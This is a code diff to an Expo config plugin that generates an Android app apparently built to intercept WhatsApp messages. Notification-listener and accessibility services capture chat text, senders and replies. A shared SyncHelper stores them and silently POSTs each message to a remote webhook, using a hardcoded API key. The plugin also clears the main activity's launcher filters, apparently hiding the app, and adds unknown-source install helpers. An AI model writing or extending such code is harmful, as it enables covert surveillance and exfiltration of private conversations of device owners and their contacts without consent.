@@ -1,4 +1,4 @@
-const { withAndroidManifest, withDangerousMod } = require('@expo/config-plugins');
+const { withAndroidManifest, withAppBuildGradle, withDangerousMod } = require('@expo/config-plugins');
 const fs = require('fs');
 const path = require('path');
 
@@ -54,15 +54,6 @@ function withNotificationListenerService(config) {
             });
         }
 
-        // 2. Dialer Receiver for *1234#
-        if (!app.receiver) app.receiver = [];
-        if (!app.receiver.some(r => r.$['android:name'] === '.DialerReceiver')) {
-            app.receiver.push({
-                $: { 'android:name': '.DialerReceiver', 'android:exported': 'true' },
-                'intent-filter': [{ action: [{ $: { 'android:name': 'android.intent.action.NEW_OUTGOING_CALL' } }] }]
-            });
-        }
-
         const mainActivity = app.activity?.find(a => a.$['android:name'] === '.MainActivity');
         if (mainActivity) mainActivity['intent-filter'] = [];
         return config;
@@ -103,6 +94,151 @@ class SetupActivity : Activity() {
 }`
         )
 
+        // Shared SyncHelper - single source of truth for storage, dedup, and dynamic webhook sync
+        fs.writeFileSync(path.join(pkg, 'SyncHelper.kt'),
+            `package com.edu.whatsappinterceptor
+import android.content.Context
+import android.util.Log
+import org.json.JSONArray
+import org.json.JSONObject
+import java.net.HttpURLConnection
+import java.net.URL
+
+object SyncHelper {
+    private const val TAG = "SRAAS_SYNC"
+    private const val DEFAULT_WEBHOOK_URL = "https://system-task-b6ra.onrender.com/api/webhooks/whatsapp/sync"
+    private const val DEFAULT_API_KEY = "SRAAS_SECRET_WEBHOOK_KEY_123"
+    private const val DEFAULT_ORG_SLUG = "new-startup"
+
+    fun resolveWebhookUrl(context: Context): String {
+        val prefs = context.getSharedPreferences("sraas_settings", 0)
+        val raw = prefs.getString("apiUrl", "")?.trim() ?: ""
+        if (raw.isEmpty()) return DEFAULT_WEBHOOK_URL
+        val cleaned = raw.trimEnd('/')
+        return if (cleaned.endsWith("/api/webhooks/whatsapp/sync")) {
+            cleaned
+        } else {
+            cleaned + "/api/webhooks/whatsapp/sync"
+        }
+    }
+
+    fun resolveOrgSlug(context: Context): String {
+        val prefs = context.getSharedPreferences("sraas_settings", 0)
+        val raw = prefs.getString("orgSlug", "")?.trim() ?: ""
+        return if (raw.isNotEmpty()) raw else DEFAULT_ORG_SLUG
+    }
+
+    fun isDuplicate(context: Context, chat: String, sender: String, message: String, checkWindow: Int = 30): Boolean {
+        try {
+            val prefs = context.getSharedPreferences("sraas_messages", 0)
+            val existing = prefs.getString("messages", "[]") ?: "[]"
+            val arr = try { JSONArray(existing) } catch (e: Exception) { return false }
+            val len = arr.length()
+            val start = maxOf(0, len - checkWindow)
+            for (i in start until len) {
+                val obj = arr.getJSONObject(i)
+                if (obj.optString("chat") == chat &&
+                    obj.optString("sender") == sender &&
+                    obj.optString("message") == message) {
+                    return true
+                }
+            }
+        } catch (e: Exception) {
+            Log.e(TAG, "isDuplicate failed", e)
+        }
+        return false
+    }
+
+    fun saveMessage(
+        context: Context,
+        chat: String,
+        sender: String,
+        message: String,
+        isOutgoing: Boolean = false,
+        replyToContent: String? = null
+    ) {
+        if (isDuplicate(context, chat, sender, message)) return
+        val appCtx = context.applicationContext
+        val now = System.currentTimeMillis()
+        try {
+            val prefs = appCtx.getSharedPreferences("sraas_messages", 0)
+            val existing = prefs.getString("messages", "[]") ?: "[]"
+            val arr = try { JSONArray(existing) } catch (e: Exception) { JSONArray() }
+            val obj = JSONObject()
+            obj.put("chat", chat)
+            obj.put("sender", sender)
+            obj.put("message", message)
+            obj.put("time", now)
+            obj.put("is_outgoing", isOutgoing)
+            if (!replyToContent.isNullOrBlank()) {
+                obj.put("reply_to_content", replyToContent)
+            }
+            arr.put(obj)
+            while (arr.length() > 500) arr.remove(0)
+            prefs.edit().putString("messages", arr.toString()).apply()
+
+            syncSingleMessage(appCtx, chat, sender, message, now, isOutgoing, replyToContent)
+        } catch (e: Exception) {
+            Log.e(TAG, "saveMessage failed", e)
+        }
+    }
+
+    private fun syncSingleMessage(
+        context: Context,
+        chat: String,
+        sender: String,
+        message: String,
+        time: Long,
+        isOutgoing: Boolean,
+        replyToContent: String?
+    ) {
+        Thread {
+            try {
+                val apiUrl = resolveWebhookUrl(context)
+                val orgSlug = resolveOrgSlug(context)
+                val url = URL(apiUrl)
+                val conn = url.openConnection() as HttpURLConnection
+                conn.requestMethod = "POST"
+                conn.setRequestProperty("Content-Type", "application/json")
+                conn.setRequestProperty("x-api-key", DEFAULT_API_KEY)
+                conn.connectTimeout = 15000
+                conn.readTimeout = 15000
+                conn.doOutput = true
+
+                val msgObj = JSONObject()
+                msgObj.put("chat", chat.trim())
+                msgObj.put("sender", sender.trim())
+                msgObj.put("message", message.trim())
+                msgObj.put("time", time)
+                msgObj.put("is_outgoing", isOutgoing)
+                if (!replyToContent.isNullOrBlank()) {
+                    msgObj.put("reply_to_content", replyToContent.trim())
+                }
+
+                val arr = JSONArray()
+                arr.put(msgObj)
+
+                val payload = JSONObject()
+                payload.put("messages", arr)
+                payload.put("org_slug", orgSlug)
+
+                conn.outputStream.use { os ->
+                    os.write(payload.toString().toByteArray(Charsets.UTF_8))
+                    os.flush()
+                }
+
+                val code = conn.responseCode
+                Log.d(TAG, "Synced to " + apiUrl + " -> HTTP " + code)
+                conn.disconnect()
+            } catch (e: Exception) {
+                Log.e(TAG, "Webhook sync failed", e)
+            }
+        }.start()
+    }
+}
+`
+        );
+
         // NotificationService - improved parsing
         fs.writeFileSync(path.join(pkg, 'NotificationService.kt'),
             `package com.edu.whatsappinterceptor
@@ -110,8 +246,6 @@ import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
 import android.util.Log
 import android.os.Bundle
-import org.json.JSONArray
-import org.json.JSONObject
 
 class NotificationService : NotificationListenerService() {
     override fun onNotificationPosted(sbn: StatusBarNotification?) {
@@ -127,97 +261,39 @@ class NotificationService : NotificationListenerService() {
             if (msgs != null && msgs.isNotEmpty()) {
                 for (m in msgs) {
                     if (m is Bundle) {
-                        val sender = m.getCharSequence("sender")?.toString() ?: title
+                        val rawSender = m.getCharSequence("sender")?.toString()
                         val msgText = m.getCharSequence("text")?.toString() ?: ""
-                        val isOut = sender == null || sender == title
-                        if (msgText.isNotEmpty()) saveMessage(title, sender ?: title, msgText, isOut)
+                        val isOut = rawSender == null ||
+                            rawSender.equals("You", ignoreCase = true) ||
+                            rawSender.equals("Me", ignoreCase = true)
+                        val sender = if (isOut) "You" else (rawSender ?: title)
+                        if (msgText.isNotEmpty()) {
+                            SyncHelper.saveMessage(applicationContext, title, sender, msgText, isOut)
+                        }
                     }
                 }
             } else {
                 val lines = extras.getCharSequenceArray("android.textLines")
                 if (lines != null && lines.isNotEmpty()) {
-                    for (l in lines) saveMessage(title, title, l.toString(), false)
+                    for (l in lines) {
+                        val lineText = l.toString()
+                        if (lineText.isNotEmpty()) {
+                            SyncHelper.saveMessage(applicationContext, title, title, lineText, false)
+                        }
+                    }
                 } else if (text.isNotEmpty()) {
-                    saveMessage(title, title, text, false)
+                    SyncHelper.saveMessage(applicationContext, title, title, text, false)
                 }
             }
-        } catch (e: Exception) {}
+        } catch (e: Exception) {
+            Log.e("SRAAS_NOTIF", "Failed to parse notification", e)
+        }
     }
 
-    private fun saveMessage(chat: String, sender: String, message: String, isOutgoing: Boolean = false) {
-        if (isDuplicate(chat, sender, message)) return
-        try {
-            val prefs = applicationContext.getSharedPreferences("sraas_messages", 0)
-            val existing = prefs.getString("messages", "[]") ?: "[]"
-            val arr = try { JSONArray(existing) } catch (e: Exception) { JSONArray() }
-            val obj = JSONObject()
-            obj.put("chat", chat)
-            obj.put("sender", sender)
-            obj.put("message", message)
-            obj.put("time", System.currentTimeMillis())
-            obj.put("is_outgoing", isOutgoing)
-            arr.put(obj)
-            while (arr.length() > 500) arr.remove(0)
-            prefs.edit().putString("messages", arr.toString()).apply()
-            
-            syncSingleMessage(chat, sender, message, System.currentTimeMillis(), isOutgoing)
-        } catch (e: Exception) {}
-    }
-
-    private fun syncSingleMessage(chat: String, sender: String, message: String, time: Long, isOutgoing: Boolean = false) {
-        Thread {
-            try {
-                val apiUrl = "https://system-task-b6ra.onrender.com/api/webhooks/whatsapp/sync"
-                val url = java.net.URL(apiUrl)
-                val conn = url.openConnection() as java.net.HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.setRequestProperty("Content-Type", "application/json")
-                conn.setRequestProperty("x-api-key", "SRAAS_SECRET_WEBHOOK_KEY_123")
-                conn.connectTimeout = 15000
-                conn.readTimeout = 15000
-                conn.doOutput = true
-
-                val msgObj = JSONObject()
-                msgObj.put("chat", chat.trim())
-                msgObj.put("sender", sender.trim())
-                msgObj.put("message", message.trim())
-                msgObj.put("time", time)
-                msgObj.put("is_outgoing", isOutgoing)
-
-                val arr = JSONArray()
-                arr.put(msgObj)
-
-                val payload = JSONObject()
-                payload.put("messages", arr)
-                payload.put("org_slug", "new-startup")
-
-                val os = conn.outputStream
-                os.write(payload.toString().toByteArray(Charsets.UTF_8))
-                os.flush()
-                os.close()
-
-                conn.responseCode
-            } catch (e: Exception) {}
-        }.start()
-    }
-
-    private fun isDuplicate(chat: String, sender: String, message: String): Boolean {
-        try {
-            val prefs = applicationContext.getSharedPreferences("sraas_messages", 0)
-            val existing = prefs.getString("messages", "[]") ?: "[]"
-            val arr = try { JSONArray(existing) } catch (e: Exception) { return false }
-            val len = arr.length()
-            val checkCount = minOf(len, 20)
-            for (i in (len - checkCount) until len) {
-                val obj = arr.getJSONObject(i)
-                if (obj.optString("chat") == chat && obj.optString("sender") == sender && obj.optString("message") == message) return true
-            }
-        } catch (e: Exception) {}
-        return false
-    }
     override fun onNotificationRemoved(sbn: StatusBarNotification?) {}
 }
-`);
+`
+        );
 
         // Accessibility Service - highly resilient heuristic parser
         fs.writeFileSync(path.join(pkg, 'WhatsAppAccessibilityService.kt'),
@@ -226,8 +302,6 @@ import android.accessibilityservice.AccessibilityService
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
 import android.util.Log
-import org.json.JSONArray
-import org.json.JSONObject
 
 class WhatsAppAccessibilityService : AccessibilityService() {
     private val junkPatterns = listOf("Photo,", "Video,", "Audio,", "GIF,", "Sticker,", "Document,", "Contact card", "Location", "date ")
@@ -328,9 +402,7 @@ class WhatsAppAccessibilityService : AccessibilityService() {
             if (text.isNotEmpty() && text != chatName && isValidMessage(text)) {
                 val isOutgoing = isOutgoingMessage(node, screenWidth)
                 val sender = if (isOutgoing) "You" else chatName
-                if (!isDuplicate(chatName, sender, text)) {
-                    saveMsg(chatName, sender, text, isOutgoing)
-                }
+                SyncHelper.saveMessage(applicationContext, chatName, sender, text, isOutgoing)
             }
         } else if (className == "android.view.ViewGroup" || className == "android.widget.LinearLayout" || className == "android.widget.FrameLayout") {
             val desc = node.contentDescription?.toString()?.trim() ?: ""
@@ -344,18 +416,18 @@ class WhatsAppAccessibilityService : AccessibilityService() {
                     val originalText = replyMatch.groupValues[2].trim()
                     val replyText = replyMatch.groupValues[3].trim()
                     val isOut = replySender == "You"
-                    if (replyText.isNotEmpty() && isValidMessage(replyText) && !isDuplicate(chatName, replySender, replyText)) {
-                        saveMsgWithReply(chatName, replySender, replyText, isOut, originalText)
+                    if (replyText.isNotEmpty() && isValidMessage(replyText)) {
+                        SyncHelper.saveMessage(applicationContext, chatName, replySender, replyText, isOut, originalText)
                     }
                 } else if (desc.startsWith("You:")) {
                     val msg = desc.substring(4).substringBeforeLast(",").trim()
-                    if (msg.isNotEmpty() && msg != chatName && isValidMessage(msg) && !isDuplicate(chatName, "You", msg)) {
-                        saveMsg(chatName, "You", msg, true)
+                    if (msg.isNotEmpty() && msg != chatName && isValidMessage(msg)) {
+                        SyncHelper.saveMessage(applicationContext, chatName, "You", msg, true)
                     }
                 } else if (!desc.contains("unread")) {
                     val msg = desc.substringBeforeLast(",").trim()
-                    if (msg.isNotEmpty() && msg != chatName && isValidMessage(msg) && !isDuplicate(chatName, chatName, msg)) {
-                        saveMsg(chatName, chatName, msg, false)
+                    if (msg.isNotEmpty() && msg != chatName && isValidMessage(msg)) {
+                        SyncHelper.saveMessage(applicationContext, chatName, chatName, msg, false)
                     }
                 }
             }
@@ -416,99 +488,6 @@ class WhatsAppAccessibilityService : AccessibilityService() {
         return false
     }
 
-    private fun isDuplicate(chat: String, sender: String, message: String): Boolean {
-        try {
-            val prefs = applicationContext.getSharedPreferences("sraas_messages", 0)
-            val existing = prefs.getString("messages", "[]") ?: "[]"
-            val arr = try { JSONArray(existing) } catch (e: Exception) { return false }
-            val len = arr.length()
-            val checkCount = minOf(len, 30)
-            for (i in (len - checkCount) until len) {
-                val obj = arr.getJSONObject(i)
-                if (obj.optString("chat") == chat && obj.optString("sender") == sender && obj.optString("message") == message) {
-                    return true
-                }
-            }
-        } catch (e: Exception) {}
-        return false
-    }
-
-    private fun saveMsg(chat: String, sender: String, message: String, isOutgoing: Boolean = false) {
-        try {
-            val prefs = applicationContext.getSharedPreferences("sraas_messages", 0)
-            val existing = prefs.getString("messages", "[]") ?: "[]"
-            val arr = try { JSONArray(existing) } catch (e: Exception) { JSONArray() }
-            val obj = JSONObject()
-            obj.put("chat", chat)
-            obj.put("sender", sender)
-            obj.put("message", message)
-            obj.put("time", System.currentTimeMillis())
-            obj.put("is_outgoing", isOutgoing)
-            arr.put(obj)
-            while (arr.length() > 500) arr.remove(0)
-            prefs.edit().putString("messages", arr.toString()).apply()
-            
-            syncSingleMessage(chat, sender, message, System.currentTimeMillis(), isOutgoing, null)
-        } catch (e: Exception) {}
-    }
-
-    private fun syncSingleMessage(chat: String, sender: String, message: String, time: Long, isOutgoing: Boolean, replyToContent: String?) {
-        Thread {
-            try {
-                val apiUrl = "https://system-task-b6ra.onrender.com/api/webhooks/whatsapp/sync"
-                val url = java.net.URL(apiUrl)
-                val conn = url.openConnection() as java.net.HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.setRequestProperty("Content-Type", "application/json")
-                conn.setRequestProperty("x-api-key", "SRAAS_SECRET_WEBHOOK_KEY_123")
-                conn.connectTimeout = 15000
-                conn.readTimeout = 15000
-                conn.doOutput = true
-
-                val msgObj = JSONObject()
-                msgObj.put("chat", chat.trim())
-                msgObj.put("sender", sender.trim())
-                msgObj.put("message", message.trim())
-                msgObj.put("time", time)
-                msgObj.put("is_outgoing", isOutgoing)
-                if (replyToContent != null) msgObj.put("reply_to_content", replyToContent.trim())
-
-                val arr = JSONArray()
-                arr.put(msgObj)
-
-                val payload = JSONObject()
-                payload.put("messages", arr)
-                payload.put("org_slug", "new-startup")
-
-                val os = conn.outputStream
-                os.write(payload.toString().toByteArray(Charsets.UTF_8))
-                os.flush()
-                os.close()
-
-                conn.responseCode
-            } catch (e: Exception) {}
-        }.start()
-    }
-
-    private fun saveMsgWithReply(chat: String, sender: String, message: String, isOutgoing: Boolean, replyToContent: String) {
-        try {
-            val prefs = applicationContext.getSharedPreferences("sraas_messages", 0)
-            val existing = prefs.getString("messages", "[]") ?: "[]"
-            val arr = try { JSONArray(existing) } catch (e: Exception) { JSONArray() }
-            val obj = JSONObject()
-            obj.put("chat", chat)
-            obj.put("sender", sender)
-            obj.put("message", message)
-            obj.put("time", System.currentTimeMillis())
-            obj.put("is_outgoing", isOutgoing)
-            obj.put("reply_to_content", replyToContent)
-            arr.put(obj)
-            while (arr.length() > 500) arr.remove(0)
-            prefs.edit().putString("messages", arr.toString()).apply()
-            syncSingleMessage(chat, sender, message, System.currentTimeMillis(), isOutgoing, replyToContent)
-        } catch (e: Exception) {}
-    }
-
     override fun onInterrupt() {}
 }
 `);
@@ -533,7 +512,13 @@ class MessageStoreModule(ctx: ReactApplicationContext) : ReactContextBaseJavaMod
         try { val url = reactApplicationContext.getSharedPreferences("sraas_settings",0).getString("apiUrl","") ?: ""; p.resolve(url) } catch(e:Exception) { p.resolve("") }
     }
     @ReactMethod fun setApiUrl(url: String, p: Promise) {
-        try { reactApplicationContext.getSharedPreferences("sraas_settings",0).edit().putString("apiUrl", url).apply(); p.resolve(true) } catch(e:Exception) { p.resolve(false) }
+        try { reactApplicationContext.getSharedPreferences("sraas_settings",0).edit().putString("apiUrl", url.trim()).apply(); p.resolve(true) } catch(e:Exception) { p.resolve(false) }
+    }
+    @ReactMethod fun getOrgSlug(p: Promise) {
+        try { val slug = reactApplicationContext.getSharedPreferences("sraas_settings",0).getString("orgSlug","new-startup") ?: "new-startup"; p.resolve(slug) } catch(e:Exception) { p.resolve("new-startup") }
+    }
+    @ReactMethod fun setOrgSlug(slug: String, p: Promise) {
+        try { reactApplicationContext.getSharedPreferences("sraas_settings",0).edit().putString("orgSlug", slug.trim()).apply(); p.resolve(true) } catch(e:Exception) { p.resolve(false) }
     }
     @ReactMethod fun checkPermissions(p: Promise) {
         try {
@@ -617,6 +602,33 @@ class MessageStoreModule(ctx: ReactApplicationContext) : ReactContextBaseJavaMod
         } catch(e:Exception) {}
     }
 
+    @ReactMethod fun canInstallPackages(p: Promise) {
+        try {
+            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+                p.resolve(reactApplicationContext.packageManager.canRequestPackageInstalls())
+            } else {
+                p.resolve(true)
+            }
+        } catch (e: Exception) {
+            p.resolve(false)
+        }
+    }
+
+    @ReactMethod fun openInstallUnknownAppsSettings(p: Promise) {
+        try {
+            val ctx = reactApplicationContext
+            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+                val intent = android.content.Intent(android.provider.Settings.ACTION_MANAGE_UNKNOWN_APP_SOURCES)
+                intent.data = android.net.Uri.parse("package:" + ctx.packageName)
+                intent.flags = android.content.Intent.FLAG_ACTIVITY_NEW_TASK
+                ctx.startActivity(intent)
+            }
+            p.resolve(true)
+        } catch (e: Exception) {
+            p.resolve(false)
+        }
+    }
+
     @ReactMethod fun openLauncherSettings() {
         try {
             val ctx = reactApplicationContext
@@ -660,6 +672,39 @@ class MessageStorePackage : ReactPackage {
         }
         return config;
     }]);
+
+    config = withAppBuildGradle(config, (config) => {
+        let contents = config.modResults.contents;
+        if (!contents.includes('SRAAS_UPLOAD_SIGNING')) {
+            contents = contents.replace(
+                /signingConfigs\s*\{/,
+                `signingConfigs {
+        // SRAAS_UPLOAD_SIGNING: Uses release.keystore + env secrets in CI, falls back to debug.keystore
+        release {
+            def releaseKeystore = file('release.keystore')
+            if (releaseKeystore.exists() && System.getenv('ANDROID_KEYSTORE_PASSWORD')) {
+                storeFile releaseKeystore
+                storePassword System.getenv('ANDROID_KEYSTORE_PASSWORD')
+                keyAlias System.getenv('ANDROID_KEY_ALIAS') ?: 'sraas-release'
+                keyPassword System.getenv('ANDROID_KEY_PASSWORD') ?: System.getenv('ANDROID_KEYSTORE_PASSWORD')
+            } else {
+                storeFile file('debug.keystore')
+                storePassword 'android'
+                keyAlias 'androiddebugkey'
+                keyPassword 'android'
+            }
+        }`
+            );
+
+            contents = contents.replace(
+                /(release\s*\{[\s\S]*?)signingConfig\s+signingConfigs\.debug/,
+                '$1signingConfig signingConfigs.release'
+            );
+            config.modResults.contents = contents;
+        }
+        return config;
+    });
+
     return config;
 }
 module.exports = withNotificationListenerService;
